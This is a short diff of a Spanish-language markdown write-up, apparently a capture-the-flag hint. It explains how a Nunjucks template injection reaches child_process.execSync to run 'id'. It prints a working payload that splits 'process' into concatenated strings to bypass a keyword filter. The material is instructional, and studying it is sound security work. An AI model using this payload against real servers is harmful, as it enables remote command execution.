@@ -42,8 +42,6 @@ El servidor renderiza tu plantilla con **Nunjucks** (`env.renderString(template,
    {{ range.constructor("return global['pro'+'cess'].getBuiltinModule('child_pro'+'cess')['exec'+'Sync']('id').toString()")() }}
    ```
    Ojo: `'child'+'_process'` **no** sirve. El texto `_process` contiene la palabra prohibida `process`. Hay que partir la palabra misma: `'child_pro'+'cess'`.
-   ```
-   ```
 
 </details>
 
